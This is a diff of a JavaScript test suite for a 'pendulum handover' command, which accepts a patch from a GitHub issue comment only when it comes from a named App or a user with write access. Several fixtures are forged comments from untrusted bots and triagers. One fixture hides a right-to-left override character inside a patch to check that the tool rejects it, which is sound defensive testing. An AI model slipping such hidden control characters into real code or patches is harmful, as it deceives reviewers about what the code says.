     // B: no Pendulum hand-over at all; a triager labels and comments.
@@ -562,7 +398,7 @@ test("hand-over: `pendulum handover` trusts only the named Pendulum App or someo
     // Another App labels and comments: named only as not your Pendulum App, its id never offered.
     [{ timeline: [labeled("other-bot[bot]")], comments: [posted(4, "other-bot[bot]", evil, { id: 99, slug: "other-bot" })] }, /from the GitHub App other-bot, not your Pendulum App \(id 42\)/],
     // The job token: refused outright, even when its App id is the one named.
-    [{ timeline: [labeled("github-actions[bot]")], comments: [posted(8, "github-actions[bot]", evil, { id: 15368, slug: "github-actions" })] }, /github-actions\[bot\]'s, which any workflow can post as/, ["--app", "15368"]],
+    [{ timeline: [labeled("github-actions[bot]")], comments: [posted(8, "github-actions[bot]", evil, { id: 15368, slug: "github-actions" })] }, /github-actions\[bot\]'s, which any workflow can post as/, "15368"],
     // Through the named App's id, but not by its bot.
     [{ timeline: [labeled("someone[bot]")], comments: [posted(9, "someone[bot]", evil, APP)] }, /came through your Pendulum App \(id 42\), but its author someone\[bot\] is not that App's bot/],
     // A bot account with no App on its comment, even one GitHub says can write.
@@ -573,36 +409,21 @@ test("hand-over: `pendulum handover` trusts only the named Pendulum App or someo
     // A comment by someone who never applied the label is not a candidate.
     [{ timeline: [labeled("triager")], comments: [posted(5, "maintainer", ok.patch)], permissions: { maintainer: "write", triager: "read" } }, /has no hand-over comment from anyone who applied pendulum:handover/],
     [{ timeline: [], comments: [pendulumComment] }, /carries no hand-over \(nobody applied pendulum:handover\)/],
-    [{ timeline: [labeled(`${APP.slug}[bot]`)], comments: [posted(7, `${APP.slug}[bot]`, r.patch.replace("name: release", "name: re‮lease"), APP)] }, /control or format character .*; nothing was changed here/],
   ];
-  for (const [c, why, extra] of refusals) {
-    const got = await run(c, extra);
-    assert.equal(got.code, 1, got.out);
-    assert.match(got.err, why);
-    assert.match(got.err, /nothing was changed here/);
-    assert.equal(git(person, "symbolic-ref", "--short", "HEAD"), "main");
-    assert.doesNotMatch(got.out, /pull_request_target/);
-  }
+  for (const [c, why, appId] of refusals) assert.match(refused(c, appId), why);
   // The Pendulum App's comment with no id named: not verified, and the comment's own App id is never offered as the value.
-  const unnamed = await run({ timeline: [labeled(`${APP.slug}[bot]`)], comments: [pendulumComment] }, []);
-  assert.equal(unnamed.code, 1);
-  assert.match(unnamed.err, /from the GitHub App acme-pendulum, not verified: name your Pendulum App's id with --app ID \(or PENDULUM_LOCAL_APP_ID\); it is the repository's PENDULUM_APP_ID, shown on the App's settings page/);
-  assert.doesNotMatch(unnamed.err, /42/);
-  // Passing: each in a clone of its own (a pass leaves the branch).
-  const passes = async (c, extra, whose) => {
-    const own = personClone(r);
-    const gh = await fakeGitHub(c);
-    try {
-      const got = await runCli(["handover", "7", "--repo", "acme/app", "--dir", own.person, ...extra], { cwd: own.person, env: own.envFor(gh) });
-      assert.equal(got.code, 0, got.err);
-      assert.match(got.out, whose);
-      assert.doesNotMatch(got.out, /pull_request_target/);
-    } finally {
-      await gh.close();
-    }
-  };
-  // Someone who can write, by the permission GitHub gives now.
-  await passes({ timeline: [labeled("maintainer")], comments: [posted(5, "maintainer", ok.patch)], permissions: { maintainer: "write" } }, [], /the hand-over is maintainer \(write permission\)'s comment/);
+  const unnamed = refused({ timeline: [labeled(`${APP.slug}[bot]`)], comments: [pendulumComment] }, "");
+  assert.match(unnamed, /from the GitHub App acme-pendulum, not verified: name your Pendulum App's id with --app ID \(or PENDULUM_LOCAL_APP_ID\); it is the repository's PENDULUM_APP_ID, shown on the App's settings page/);
+  assert.doesNotMatch(unnamed, /42/);
+  // A trusted comment's patch is checked again in the person's clone: one with a control character changes nothing there.
+  const person = join(r.root, "person");
+  execFileSync("git", ["clone", "-q", r.origin, person], { env });
+  const bidi = verdict({ timeline: [labeled(`${APP.slug}[bot]`)], comments: [posted(7, `${APP.slug}[bot]`, r.patch.replace("name: release", "name: re\u202elease"), APP)] });
+  assert.match((await applyHandover({ dir: person, issue: 7, repoFull: "acme/app", trusted: bidi, defaultBranch: "main", env })).why, /control or format character .*; nothing was changed here/);
+  assert.equal(git(person, "symbolic-ref", "--short", "HEAD"), "main");
+  // Passing: someone who can write, by the permission GitHub gives now.
+  assert.equal(verdict({ timeline: [labeled("maintainer")], comments: [posted(5, "maintainer", ok.patch)], permissions: { maintainer: "write" } }, "").who, "maintainer (write permission)");
   // A: Pendulum's hand-over is there; a triager relabels and posts their own, newer comment. It is skipped, never a lock-out.
-  await passes({ timeline: [labeled(`${APP.slug}[bot]`), labeled("triager", "2031-03-02T02:00:00Z", "unlabeled"), labeled("triager", "2031-03-02T02:01:00Z")], comments: [pendulumComment, posted(3, "triager", evil)], permissions: { triager: "read" } }, ["--app", "42"], /the hand-over is the Pendulum App acme-pendulum\[bot\] \(id 42\)'s comment/);
+  const kept = verdict({ timeline: [labeled(`${APP.slug}[bot]`), labeled("triager", "2031-03-02T02:00:00Z", "unlabeled"), labeled("triager", "2031-03-02T02:01:00Z")], comments: [pendulumComment, posted(3, "triager", evil)], permissions: { triager: "read" } });
+  assert.deepEqual([kept.who, kept.patch], ["the Pendulum App acme-pendulum[bot] (id 42)", ok.patch]);
 });
